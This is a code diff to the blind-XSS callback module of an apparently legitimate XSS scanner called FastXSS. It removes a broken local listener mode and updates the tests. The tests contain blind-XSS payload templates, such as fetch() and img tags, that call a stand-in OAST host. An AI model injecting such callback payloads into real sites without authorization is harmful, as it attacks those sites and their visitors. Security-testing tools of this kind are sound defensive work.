@@ -16,9 +16,10 @@
 //! `.invalid` is reserved (RFC 2606, RFC 6761): it never resolves, so a
 //! browser that renders such a payload makes no request.
 //!
-//! Blind-XSS payloads call back to [`BlindCallback`]: the run's OAST server
-//! when `--oast-domain` is given (`//<canary>.<oast-domain>`, the same scheme
-//! as above), otherwise FastXSS's own listener on 127.0.0.1.
+//! Blind-XSS payloads call back to [`BlindCallback`]: the run's OAST server,
+//! given with `--oast-domain` (`//<canary>.<oast-domain>`, the same scheme as
+//! above). FastXSS has no callback listener of its own, so without
+//! `--oast-domain` it skips blind scanning.
 
 use crate::payloads::canary::{CANARY_RANDOM_LEN, DEFAULT_CANARY_PREFIX};
 
@@ -56,44 +57,34 @@ pub fn check_canary_fits(canary_prefix: &str, oast_domain: &str) -> Result<(), S
     Ok(())
 }
 
-/// Where blind-XSS payloads call back to.
+/// Where blind-XSS payloads call back to: the run's OAST server,
+/// `//<canary>.<domain>`. The orchestrator polls it and matches each callback
+/// to its injection by the canary (the report's `blind_injections`).
+///
+/// FastXSS used to have a listener mode as well. It never worked (its route
+/// never matched) and was removed (decision 6, Cameron, 2026-12-01).
 #[derive(Debug, Clone, PartialEq, Eq)]
-pub enum BlindCallback {
-    /// FastXSS's own listener: `http://<host>:<port>/c/<canary>`.
-    Listener { host: String, port: u16 },
-    /// The run's OAST server: `//<canary>.<domain>`. The orchestrator polls
-    /// it and matches each callback to the injection by the canary.
-    Oast { domain: String },
+pub struct BlindCallback {
+    /// The OAST domain, as validated by [`parse_oast_domain`].
+    pub domain: String,
 }
 
 impl BlindCallback {
     /// The host a payload with this canary calls.
     pub fn host(&self, canary: &str) -> String {
-        match self {
-            BlindCallback::Listener { host, .. } => host.clone(),
-            BlindCallback::Oast { domain } => format!("{canary}.{domain}"),
-        }
+        format!("{canary}.{}", self.domain)
     }
 
-    /// Fills a blind payload template's callback: `{{CALLBACK}}/c/{{CANARY}}`
-    /// becomes the canary's callback URL, and any other `{{CALLBACK}}` its
-    /// base. `{{CANARY}}` and `{{OAST}}` are left for `PayloadEngine::fill`.
+    /// Fills a blind payload template's callback: `{{CALLBACK}}/c/{{CANARY}}`,
+    /// and any other `{{CALLBACK}}`, become `//<canary>.<domain>`.
+    /// Scheme-relative, like the other external-resource payloads, so the
+    /// callback uses the page's own scheme. `{{CANARY}}` and `{{OAST}}` are
+    /// left for `PayloadEngine::fill`.
     pub fn fill(&self, template: &str, canary: &str) -> String {
-        let (url, base) = match self {
-            BlindCallback::Listener { host, port } => {
-                let base = format!("http://{host}:{port}");
-                (format!("{base}/c/{canary}"), base)
-            }
-            // Scheme-relative, like the other external-resource payloads, so
-            // the callback uses the page's own scheme.
-            BlindCallback::Oast { domain } => {
-                let url = format!("//{canary}.{domain}");
-                (url.clone(), url)
-            }
-        };
+        let url = format!("//{}", self.host(canary));
         template
             .replace(&format!("{CALLBACK_PLACEHOLDER}/c/{{{{CANARY}}}}"), &url)
-            .replace(CALLBACK_PLACEHOLDER, &base)
+            .replace(CALLBACK_PLACEHOLDER, &url)
     }
 }
 
@@ -225,7 +216,7 @@ mod tests {
 
     #[test]
     fn oast_callbacks_name_the_canary_under_the_oast_domain() {
-        let cb = BlindCallback::Oast {
+        let cb = BlindCallback {
             domain: "oast.example.com".into(),
         };
         assert_eq!(cb.host("fxssabcd1234"), "fxssabcd1234.oast.example.com");
@@ -234,25 +225,12 @@ mod tests {
             "<img src=\"//fxssabcd1234.oast.example.com\">"
         );
         assert_eq!(
-            cb.fill("fetch('{{CALLBACK}}/c/{{CANARY}}?c='+x)", "fxssabcd1234"),
-            "fetch('//fxssabcd1234.oast.example.com?c='+x)"
+            cb.fill("fetch('{{CALLBACK}}/c/{{CANARY}}')", "fxssabcd1234"),
+            "fetch('//fxssabcd1234.oast.example.com')"
         );
         assert_eq!(
             cb.fill("<a href={{CALLBACK}}>", "fxssabcd1234"),
             "<a href=//fxssabcd1234.oast.example.com>"
-        );
-    }
-
-    #[test]
-    fn listener_callbacks_keep_their_path() {
-        let cb = BlindCallback::Listener {
-            host: "127.0.0.1".into(),
-            port: 8844,
-        };
-        assert_eq!(cb.host("fxssabcd1234"), "127.0.0.1");
-        assert_eq!(
-            cb.fill("<img src=\"{{CALLBACK}}/c/{{CANARY}}\">", "fxssabcd1234"),
-            "<img src=\"http://127.0.0.1:8844/c/fxssabcd1234\">"
         );
     }
 }
